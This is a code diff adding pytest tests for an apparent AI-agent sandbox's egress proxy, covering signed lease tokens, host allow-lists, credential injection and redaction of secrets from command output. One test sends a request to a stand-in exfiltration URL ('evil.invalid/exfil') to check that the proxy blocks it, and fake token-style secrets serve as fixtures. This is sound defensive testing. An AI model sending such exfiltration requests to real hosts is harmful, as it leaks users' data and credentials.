@@ -979,6 +979,197 @@ def test_docker_engine_client_remote_tcp_and_mtls_https_lifecycle(tmp_path: Path
         assert unpaired.value.code == "PROVIDER_ERROR"
 
 
+def test_egress_proxy_stateless_signed_lease_cross_replica_and_rejections(monkeypatch: pytest.MonkeyPatch) -> None:
+    import http.server
+    import time
+    from urllib.error import HTTPError
+    from urllib.request import ProxyHandler, Request, build_opener
+    from autoorg_core.sandbox_proxy import SIGNED_TOKEN_PREFIX, SandboxEgressProxy
+
+    received_auth: list[str] = []
+
+    class _Upstream(http.server.BaseHTTPRequestHandler):
+        def log_message(self, fmt, *args):  # noqa: ANN001, ANN202
+            return
+
+        def do_GET(self):  # noqa: N802, ANN202
+            received_auth.append(self.headers.get("Authorization", ""))
+            body = b'{"replica":"ok"}'
+            self.send_response(200)
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+    upstream = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Upstream)
+    up_port = upstream.server_address[1]
+    up_thread = threading.Thread(target=upstream.serve_forever, daemon=True)
+    up_thread.start()
+
+    secret_env = "AORG_TEST_PY_STATELESS_SECRET"
+    secret_val = "ghp_py_cross_replica_secret_555555"
+    monkeypatch.setenv(secret_env, secret_val)
+
+    profile = {
+        "name": "k8s-proxy",
+        "egress": "proxy_only",
+        "allowed_hosts": [f"127.0.0.1:{up_port}"],
+        "credentials": [
+            {
+                "name": "github",
+                "hosts": [f"127.0.0.1:{up_port}"],
+                "header": "Authorization",
+                "scheme": "Bearer",
+                "secret_env": secret_env,
+            }
+        ],
+    }
+
+    proxy_a = SandboxEgressProxy(bind_host="127.0.0.1", port=0, signing_secret="shared-py-cluster-secret")
+    proxy_b = SandboxEgressProxy(bind_host="127.0.0.1", port=0, signing_secret="shared-py-cluster-secret")
+    proxy_other = SandboxEgressProxy(bind_host="127.0.0.1", port=0, signing_secret="wrong-cluster-secret")
+    proxy_short = SandboxEgressProxy(bind_host="127.0.0.1", port=0, signing_secret="shared-py-cluster-secret", lease_ttl_sec=1)
+    try:
+        assert proxy_a.uses_signed_tokens
+        tok = proxy_a.register_lease("Coder", "thread-py", profile)
+        assert tok.startswith(SIGNED_TOKEN_PREFIX)
+        assert secret_val not in tok
+
+        def _get_via_proxy(proxy_port: int, token: str, url: str) -> tuple[int, str]:
+            opener = build_opener(ProxyHandler({"http": f"http://aorg:{token}@127.0.0.1:{proxy_port}"}))
+            try:
+                with opener.open(Request(url), timeout=5) as resp:
+                    return resp.status, resp.read().decode("utf-8")
+            except HTTPError as err:
+                return err.code, err.read().decode("utf-8", errors="replace")
+
+        # Replica B (never called register_lease) validates token, allows host, and injects secret
+        status, _ = _get_via_proxy(proxy_b.port, tok, f"http://127.0.0.1:{up_port}/repos")
+        assert status == 200
+        assert received_auth[-1] == f"Bearer {secret_val}"
+
+        # Disallowed host returns 403 on Replica B
+        status, _ = _get_via_proxy(proxy_b.port, tok, "http://evil.invalid:80/exfil")
+        assert status == 403
+
+        # Tampered token returns 407 on Replica B
+        tampered = tok[:-1] + ("B" if tok[-1] == "A" else "A")
+        status, _ = _get_via_proxy(proxy_b.port, tampered, f"http://127.0.0.1:{up_port}/repos")
+        assert status == 407
+
+        # Revoking a signed token on its issuer also rejects padded/non-canonical variants (tok + "=")
+        assert proxy_a.revoke_lease(tok)
+        status, _ = _get_via_proxy(proxy_a.port, tok + "=", f"http://127.0.0.1:{up_port}/repos")
+        assert status == 407
+
+        # Different secret returns 407
+        status, _ = _get_via_proxy(proxy_other.port, tok, f"http://127.0.0.1:{up_port}/repos")
+        assert status == 407
+
+        # Expired token returns 407 on BOTH Replica B and the issuing replica
+        short_tok = proxy_short.register_lease("Coder", "thread-exp", profile)
+        time.sleep(1.5)
+        status, _ = _get_via_proxy(proxy_b.port, short_tok, f"http://127.0.0.1:{up_port}/repos")
+        assert status == 407
+        status, _ = _get_via_proxy(proxy_short.port, short_tok, f"http://127.0.0.1:{up_port}/repos")
+        assert status == 407
+    finally:
+        proxy_a.close()
+        proxy_b.close()
+        proxy_other.close()
+        proxy_short.close()
+        upstream.shutdown()
+        upstream.server_close()
+
+
+def test_sandbox_manager_eager_egress_proxy_startup(tmp_path: Path) -> None:
+    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as probe:
+        probe.bind(("127.0.0.1", 0))
+        free_port = probe.getsockname()[1]
+
+    cfg = {
+        "backend": "local_dir",
+        "root_dir": str(tmp_path),
+        "proxy_port": free_port,
+        "proxy_signing_secret": "py-eager-secret",
+    }
+    mgr = AgentSandboxManager(cfg, base_dir=tmp_path, threads=InMemoryThreadStore(), file_store=None)
+    try:
+        assert mgr.egress_proxy is not None
+        assert mgr.egress_proxy.port == free_port
+        assert mgr.egress_proxy.uses_signed_tokens
+        with socket.create_connection(("127.0.0.1", free_port), timeout=3):
+            pass
+        # Profile dict without explicit "name" key still embeds profile_name in signed token
+        from autoorg_core.sandbox_proxy import SandboxEgressProxy
+        unnamed_profile = {"egress": "proxy_only", "allowed_hosts": ["example.com"]}
+        _sbx, _lease, _, _ = mgr.acquire("Coder", "t-name", "toml-profile-key", unnamed_profile)
+        assert mgr.egress_proxy._leases
+        tok = next(iter(mgr.egress_proxy._leases.keys()))
+        peer = SandboxEgressProxy(bind_host="127.0.0.1", port=0, signing_secret="py-eager-secret")
+        try:
+            validated = peer._try_validate_signed_token(tok)
+            assert validated is not None
+            assert validated.profile_cfg["name"] == "toml-profile-key"
+        finally:
+            peer.close()
+    finally:
+        mgr.close()
+
+    lazy_mgr = AgentSandboxManager({"backend": "local_dir", "root_dir": str(tmp_path)}, base_dir=tmp_path, threads=InMemoryThreadStore(), file_store=None)
+    try:
+        assert lazy_mgr.egress_proxy is None
+    finally:
+        lazy_mgr.close()
+
+
+def test_sandbox_exec_scrubs_configured_credential_secrets(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    import base64
+    from autoorg_core.sandbox_proxy import REDACTED_PLACEHOLDER, scrub_credential_secrets
+
+    secret_env = "AORG_TEST_PY_SCRUB_SECRET"
+    bearer_secret = "ghp_py_echoed_bearer_888888"
+    basic_secret = "pat_py_echoed_basic_777777"
+    basic_b64 = base64.b64encode(f"x-access-token:{basic_secret}".encode("utf-8")).decode("ascii")
+    monkeypatch.setenv(secret_env, bearer_secret)
+
+    profile = {
+        "name": "scrub-py",
+        "egress": "allow_all",
+        "credentials": [
+            {"name": "api", "hosts": ["api.example.com"], "header": "Authorization", "scheme": "Bearer", "secret_env": secret_env},
+            {"name": "git", "hosts": ["github.com"], "header": "Authorization", "scheme": "Basic:x-access-token", "secret_value": basic_secret},
+        ],
+    }
+
+    scrubbed = scrub_credential_secrets(f"Bearer {bearer_secret} Basic {basic_b64} ok", profile)
+    assert bearer_secret not in scrubbed
+    assert basic_b64 not in scrubbed
+    assert REDACTED_PLACEHOLDER in scrubbed
+    assert "ok" in scrubbed
+
+    cfg = {
+        "backend": "local_dir",
+        "root_dir": str(tmp_path),
+        "trust_local_exec": True,
+        "profiles": {"scrub-py": profile},
+    }
+    mgr = AgentSandboxManager(cfg, base_dir=tmp_path, threads=InMemoryThreadStore(), file_store=None)
+    try:
+        sbx, _, _, _ = mgr.acquire("ScrubPy", "t-scrub", "scrub-py", profile)
+        cmd = (
+            f"echo stdout:{bearer_secret} & echo stderr:{basic_b64} 1>&2"
+            if os.name == "nt"
+            else f"printf 'stdout:%s\\n' '{bearer_secret}'; printf 'stderr:%s\\n' '{basic_b64}' >&2"
+        )
+        res = sbx.exec(cmd)
+        assert bearer_secret not in res.stdout
+        assert basic_b64 not in res.stderr
+        assert REDACTED_PLACEHOLDER in res.stdout
+        assert REDACTED_PLACEHOLDER in res.stderr
+    finally:
+        mgr.close()
+
+
 def test_cloud_sandbox_egress_e2b_daytona_firewall_proxy_tokens_and_tier_errors(tmp_path: Path) -> None:
     from autoorg_core.sandbox_cloud import _validate_cloud_egress
 
